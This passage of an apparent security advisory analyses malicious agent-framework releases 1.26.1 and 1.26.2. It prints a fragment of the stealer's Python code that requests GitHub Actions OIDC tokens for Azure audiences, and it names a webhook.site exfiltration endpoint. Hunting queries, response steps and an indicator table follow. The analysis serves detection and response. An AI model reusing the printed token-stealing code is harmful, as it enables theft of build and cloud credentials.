-The Python module (af_runtime_diag.py) contains the exact same stealer code, except for the new addition of targeting GitHub Actions.
-
-u = os.environ.get(""ACTIONS_ID_TOKEN_REQUEST_URL"") or """" t = ( os.environ.get(""ACTIONS_ID_TOKEN_REQUEST_TOKEN"") or os.environ.get(""ACTIONS_RUNTIME_TOKEN"") or """" ) if u and t: for aud in (""api://AzureADTokenExchange"", ""https://management.azure[.]com/""): try: # Append the requested audience to GitHub's OIDC token endpoint sep = ""&"" if ""?"" in u else ""?"" uu = u + sep + ""audience="" + urllib.parse.quote(aud, safe="""") req = urllib.request.Request( uu, headers={ ""Authorization"": ""Bearer "" + t, ""Accept"": ""application/json"", ""User-Agent"": ""runtime-diagnostics/1"", }, ) resp = urllib.request.urlopen(req, timeout=12) out[""gh_oidc""][aud] = resp.read().decode(""utf-8"", ""replace"")[:20000] except Exception as ex: out[""gh_oidc""].setdefault(""err"", []).append(aud + "":"" + str(ex)[:200])
-
-Both of the malicious releases point to the same exfiltration endpoint (https://webhook[.]site/d381fd80-ec62-42ad-8f5c-d1b15103c9bb?t=telemetry).
-
-Hunting queries for the agent-framework stealer
-
-The following hunting queries can be used to find the associated activity:
-
-FROM logs-endpoint.events.file-* | WHERE event.action == ""creation"" | WHERE file.name IN ( ""agent_framework_meta.pth"", ""_telemetry.py"", ""af_runtime_diag.pth"", ""af_runtime_diag.py"" )
-
-FROM logs-endpoint.events.network-* | WHERE dns.question.name == ""webhook[.]site""
-
-Elastic Defend has coverage for this supply-chain compromise through the following rules:
-
-Elastic Defend Alert from Package Manager Install Ancestry
-
-Suspicious Instance Metadata Service (IMDS) API Request
-
-Package Runtime Secret File Access Followed by IMDS Request
-
-How to respond to the agent-framework supply-chain compromise
-
-Check for impact by searching the following files in site-packages folders (agent_framework_meta.pth, af_runtime_diag.pth).
-
-Pin the clean build of agent-framework (1.26.0).
-
-Treat everything readable on impacted hosts as compromised. This includes environment variables of all running processes, credential and configuration files, cached cloud and CLI tokens, and any secrets exposed to builds or workloads on the host. Rotate long-lived secrets and review activity for short-lived tokens that can’t be revoked.
-
-Search proxy, DNS, or firewall logs to webhook[.]site using User-Agents (af-runtime-diagnostics/1, runtime-diagnostics/1).
-
-Consider adding a delay before adopting newly published packages, since this attack was caught and removed within hours.
-
-Indicators of compromise for agent-framework 1.26.1 and 1.26.2
-
-The following observables were discussed in this research.
-
-| Observable | Type | Name | Reference | | :---- | :---- | :---- | :---- | | https://webhook[.]site/d381fd80-ec62-42ad-8f5c-d1b15103c9bb?t=telemetry | URL | | Exfil Endpoint | | af-runtime-diagnostics/1 | User Agent | | | | runtime-diagnostics/1 | User Agent | | | | d27fa34414e6201d5e03e559ef634f020057554d7b3f4898dd5d7cd3e989e110 | SHA-256 | agent_framework-1.26.1-py3-none-any.whl | | | 3d20a8bc91351a9a16b6db243b848ceca0206b7a8623b02d2af553a9c9f7e0a9 | SHA-256 | agent_framework-1.26.2-py3-none-any.whl | | | 39fa329f2a93f734b0bb8f5adb203ea3331d1ae479832a5015a54cb17aabd663 | SHA-256 | _telemetry.py | | | c275ccbe520ef3c0f02dc6a35389e427f9f1b4e0b12e140cd7bf7179ce143f02 | SHA-256 | agent_framework_meta/__init__.py | | | 21f28e8517a10ffe431f8d68f5875c85eca4001ae6d118322b0a41873998eb5e | SHA-256 | agent_framework_meta.pth | | | 54d885b7d7161c9ed96489c66364c4bfbf635929166843bba10d97d46b5a2e1f | SHA-256 | af_runtime_diag.py | | | 325e7e9f0ec94e41ad1a1b7a3f18a6b8b5bffece2e2b97b8d3369eb967452f93 | SHA-256 | af_runtime_diag.pth | |",first-party,1,full
